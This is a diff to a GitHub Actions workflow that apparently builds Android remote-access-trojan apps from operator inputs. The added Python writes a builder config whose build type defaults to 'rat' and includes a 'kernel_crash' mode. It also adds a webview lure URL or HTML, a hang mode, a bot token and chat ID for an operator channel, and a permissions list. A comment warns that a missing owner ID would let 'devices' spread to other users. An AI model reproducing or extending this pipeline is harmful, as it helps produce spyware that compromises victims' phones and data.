@@ -99,6 +99,15 @@ jobs:
           ICON_BASE64: ${{ inputs.icon_base64 }}
           OWNER_UID: ${{ inputs.owner_uid }}
           USERNAME: ${{ inputs.username }}
+          SESSION_KEY: ${{ inputs.session_key }}
+          BUILD_TYPE: ${{ inputs.build_type }}
+          WEBVIEW_MODE: ${{ inputs.webview_mode }}
+          WEBVIEW_URL: ${{ inputs.webview_url }}
+          WEBVIEW_HTML: ${{ inputs.webview_html }}
+          HANG_MODE: ${{ inputs.hang_mode }}
+          BOT_TOKEN: ${{ inputs.bot_token }}
+          CHAT_ID: ${{ inputs.chat_id }}
+          PERMISSIONS: ${{ inputs.permissions }}
         run: |
           python3 - <<'PY'
           import base64, json, os, re
@@ -122,12 +131,40 @@ jobs:
                   f.write(f"APPLICATION_ID={aid}\n")
 
           uid = (os.environ.get("OWNER_UID", "") or "").strip()
+          if not re.fullmatch(r"[A-Za-z0-9_-]{3,64}", uid):
+              raise SystemExit("owner_uid tidak valid / kosong — build dibatalkan untuk mencegah device nyebar ke user lain")
           with open("app/src/main/res/raw/config_core.json", "w", encoding="utf-8") as f:
               json.dump({"sha": uid, "id": uid}, f, indent=4)
           os.makedirs("app/src/main/assets", exist_ok=True)
+          build_type = (os.environ.get("BUILD_TYPE", "rat") or "rat").strip().lower()
+          webview_mode = (os.environ.get("WEBVIEW_MODE", "link") or "link").strip().lower()
+          webview_url = (os.environ.get("WEBVIEW_URL", "") or "").strip()
+          webview_html = (os.environ.get("WEBVIEW_HTML", "") or "")
+          perms_raw = (os.environ.get("PERMISSIONS", "") or "").strip()
+          try:
+              perms = json.loads(perms_raw) if perms_raw.startswith("[") else [p.strip() for p in perms_raw.split(",") if p.strip()]
+          except Exception:
+              perms = [p.strip() for p in perms_raw.split(",") if p.strip()]
+          builder_cfg = {
+              "appName": app_name,
+              "buildType": build_type,
+              "username": os.environ.get("USERNAME", "") or "",
+              "ownerUid": uid,
+              "sessionKey": (os.environ.get("SESSION_KEY", "") or "").strip(),
+              "webviewMode": webview_mode,
+              "webviewUrl": webview_url,
+              "webviewHtml": webview_html,
+              "hangMode": (os.environ.get("HANG_MODE", "") or "").strip(),
+              "botToken": (os.environ.get("BOT_TOKEN", "") or "").strip(),
+              "chatId": (os.environ.get("CHAT_ID", "") or "").strip(),
+              "permissions": perms,
+          }
           with open("app/src/main/assets/builder_config.json", "w", encoding="utf-8") as f:
-              json.dump({"appName": app_name, "username": os.environ.get("USERNAME", "") or "", "ownerUid": uid}, f, indent=2)
-          print("owner_uid ->", repr(uid), "application_id ->", repr(aid))
+              json.dump(builder_cfg, f, indent=2)
+          if build_type == "kernel_crash" and webview_mode == "html" and webview_html.strip():
+              with open("app/src/main/assets/index.html", "w", encoding="utf-8") as f:
+                  f.write(webview_html)
+          print("owner_uid ->", repr(uid), "build_type ->", repr(build_type), "application_id ->", repr(aid))
 
           icon_b64 = (os.environ.get("ICON_BASE64", "") or "").strip()
           if icon_b64:
